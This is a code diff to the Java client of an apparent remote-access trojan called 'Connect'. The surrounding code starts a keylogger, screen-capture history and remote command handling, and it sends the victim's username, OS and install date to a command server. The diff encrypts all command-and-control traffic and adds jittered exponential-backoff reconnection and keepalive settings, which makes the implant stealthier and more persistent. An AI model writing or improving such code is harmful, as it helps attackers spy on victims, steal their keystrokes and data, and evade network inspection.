@@ -4,6 +4,7 @@ package br.com.introcdc.connect.client;
  */
 
 import br.com.introcdc.connect.Connect;
+import br.com.introcdc.connect.CryptoUtil;
 import br.com.introcdc.connect.client.command.ClientCommand;
 import br.com.introcdc.connect.client.command.ClientCommandEnum;
 import br.com.introcdc.connect.client.components.*;
@@ -62,18 +63,28 @@ public class ConnectClient {
         new Thread(ClientKeyLoggerComponents::startKeyLogger).start();
     }
 
+    public static long CONNECTION_START = 0;
+    public static int RECONNECT_ATTEMPTS = 0;
+
     public static void registerAndStart() {
         ClientCommandEnum.registerCommands();
         new Thread(ClientControlComponents::startUpdater).start();
         EXECUTOR.schedule(runnable(() -> new Thread(ClientImageComponents::startHistory).start()), Connect.DELAY, Connect.DELAY_TYPE);
+
+        int attempt = 0;
         for (; ; ) {
             try {
+                attempt++;
+                RECONNECT_ATTEMPTS = attempt;
                 connectToServer();
+                attempt = 0;
             } catch (Exception exception) {
                 exception(exception);
             }
             try {
-                Thread.sleep(10 * 1000);
+                long delay = Math.min(5000L * (1L << Math.min(attempt, 5)), 60000);
+                long jitter = (long) (delay * 0.3 * Math.random());
+                Thread.sleep(delay + jitter);
                 System.gc();
             } catch (Exception ignored) {
             }
@@ -88,7 +99,7 @@ public class ConnectClient {
             Connect.log("Enviando: " + message);
         }
         try {
-            WRITER.println(message);
+            WRITER.println(CryptoUtil.encrypt(message));
             WRITER.flush();
         } catch (Exception exception) {
             exception(exception);
@@ -120,11 +131,16 @@ public class ConnectClient {
     public static String KEY = ClientInstallComponents.generateUniqueCode();
 
     public static void connectToServer() throws Exception {
-        Socket socket = new Socket(Connect.IP, Connect.PORT);
+        Socket socket = new Socket();
+        socket.connect(new java.net.InetSocketAddress(Connect.IP, Connect.PORT), 10000);
+        socket.setSoTimeout(0);
+        socket.setKeepAlive(true);
+        socket.setTcpNoDelay(true);
         new DataOutputStream(socket.getOutputStream()).writeUTF("MAIN");
         BufferedReader reader = new BufferedReader(new InputStreamReader(socket.getInputStream()));
         PrintWriter writer = new PrintWriter(socket.getOutputStream(), true);
         WRITER = writer;
+        CONNECTION_START = System.currentTimeMillis();
         msg("connect:" + ConnectClient.KEY + "|" + System.getProperty("user.name") + "|" + ClientFileComponents.toDate(new File(ClientInstallComponents.LOCAL_FILE).lastModified()) + "|" + System.getProperty("os.name"));
         EXECUTOR.schedule(runnable(() -> {
             new Thread(ClientImageComponents::execHistoryUpdate).start();
@@ -142,6 +158,7 @@ public class ConnectClient {
         try {
             String serverMessage;
             while ((serverMessage = reader.readLine()) != null) {
+                serverMessage = CryptoUtil.decrypt(serverMessage);
                 if (LOCAL_DEBUG) {
                     Connect.log("Recebido: " + serverMessage);
                 }
@@ -151,6 +168,7 @@ public class ConnectClient {
             msg("Ocorreu um erro no processamento da mensagem do servidor (" + exception.getMessage() + ")");
             exception(exception);
         } finally {
+            CONNECTION_START = 0;
             if (keepAliveTask != null) {
                 keepAliveTask.cancel(true);
             }
